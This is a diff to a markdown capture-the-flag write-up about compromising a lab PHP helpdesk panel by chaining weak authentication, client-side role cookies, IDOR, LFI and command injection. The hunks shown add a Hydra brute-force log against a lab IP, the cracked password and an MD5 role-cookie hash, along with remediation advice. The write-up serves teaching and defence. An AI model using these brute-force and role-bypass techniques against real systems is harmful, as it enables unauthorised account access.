@@ -12,8 +12,7 @@
 ---
 
 ## 1. Executive Summary
-*Briefly describe the attack chain (2-3 sentences). What was the initial entry point, how was privilege escalation achieved, and what is the primary business risk?*
-> **Example:** "Initial access was achieved by exploiting a [vulnerability] in [service], followed by privilege escalation via [method]. This demonstrates a critical failure in [security principle, e.g., input validation / least privilege], allowing a full system compromise."
+"This case study documents the full compromise of the 'Support Operations Panel,' a PHP-based internal helpdesk application. By chaining multiple web vulnerabilities — weak authentication, client-side trust bypass, IDOR, LFI, and OS Command Injection — an unauthenticated attacker escalated privileges to achieve Remote Code Execution (RCE) as the www-data user, ultimately retrieving the user flag THM{GOT_THE_FLAG001}."
 
 ---
 
@@ -187,7 +186,6 @@ Progress: 23275 / 23280 (99.98%)
 ### Phase 4: Exploitation (Gaining Access)
 **Goal:** Trigger the vulnerability to execute code or bypass controls on the target.
 
-- **Action:** The target application processed the correct password (`[INSERT_FOUND_PASSWORD_HERE]`) against the known username (`help@support.thm`). Due to the lack of rate limiting or account lockout mechanisms, the authentication check was successfully bypassed.
 - **Action**: The target application processed the correct password (snoopy) against the known username (help@support.thm).
 - **Result:** The server responded with an HTTP 302 Redirect and issued a valid session cookie (`PHPSESSID`), granting authenticated access to the internal Support Operations dashboard.
 ```
@@ -200,28 +198,13 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-09 06:18:
 [DATA] attacking http-post-form://10.64.138.20:80/index.php:email=^USER^&password=^PASS^:Invalid credentials
 [ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "123456" - 1 of 14344398 [child 0] (0/0)
 .....
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "brittany" - 148 of 14344398 [child 0] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "alejandra" - 149 of 14344398 [child 1] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "patricia" - 150 of 14344398 [child 7] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "rachel" - 151 of 14344398 [child 8] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "tequiero" - 152 of 14344398 [child 3] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "7777777" - 153 of 14344398 [child 9] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "cheese" - 154 of 14344398 [child 6] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "159753" - 155 of 14344398 [child 11] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "arsenal" - 156 of 14344398 [child 12] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "dolphin" - 157 of 14344398 [child 2] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "antonio" - 158 of 14344398 [child 14] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "heather" - 159 of 14344398 [child 4] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "david" - 160 of 14344398 [child 5] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "ginger" - 161 of 14344398 [child 13] (0/0)
-[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "stephanie" - 162 of 14344398 [child 15] (0/0)
 [ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "peanut" - 163 of 14344398 [child 0] (0/0)
 [ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "blink182" - 164 of 14344398 [child 7] (0/0)
 [80][http-post-form] host: 10.64.138.20   login: help@support.thm   password: snoopy
 ```
 
 ### Phase 5: Installation
-*Goal: Maintain access and escalate privileges within the application.m.*
+*Goal: Maintain access and escalate privileges within the application.*
 - **Vulnerability:** The application relied on a client-side cookie (isITUser) to determine user roles, storing the authorization state as an MD5 hash.
 - **Action:** Inspecting browser storage revealed isITUser=68934a3e9455fa72420237eb05902327. Using Hashcat, the hash was cracked:
 ```
@@ -302,7 +285,7 @@ The administrator account `specialadmin@support.thm` was identified as the next 
 ## 3. Remediation & Breaking the Kill Chain (Consultant's Perspective)
 *How do we defend against this specific attack path?*
 
-1. **Break Reconnaissance:** *Remove info.php from production. Disable directory indexing (Options -Indexes in Apache). *
+1. **Break Reconnaissance:** *Remove info.php from production. Disable directory indexing (Options -Indexes in Apache).*
 2. **Weaponisation:** *Implement rate limiting (e.g., fail2ban), CAPTCHA, and account lockout after N failed attempts.*
 3. **Break Exploitation/Delivery:** *Enforce strong password policies and MFA for all user accounts.*
 4. **Break Installation:** *Move all authorization checks to the server side. Never trust client-supplied role indicators. && Implement server-side access control: verify that the requesting user is authorized to view the requested resource.*
@@ -313,7 +296,7 @@ The administrator account `specialadmin@support.thm` was identified as the next 
 
 ## 4. Tools & References
 - **Tools:**Nmap, Gobuster, Nikto, curl, Hydra, Hashcat, Burp Suite (Proxy, Repeater)
-- **References:**
-https://owasp.org/Top10/A01_2021-Broken_Access_Control/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
-https://owasp.org/Top10/A03_2021-Injection/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
-https://www.lockheedmartin.com/en-us/capabilities/cyber/cyber-kill-chain.html?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
+**References:**
+- https://owasp.org/Top10/A01_2021-Broken_Access_Control/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
+- https://owasp.org/Top10/A03_2021-Injection/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
+- https://www.lockheedmartin.com/en-us/capabilities/cyber/cyber-kill-chain.html?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
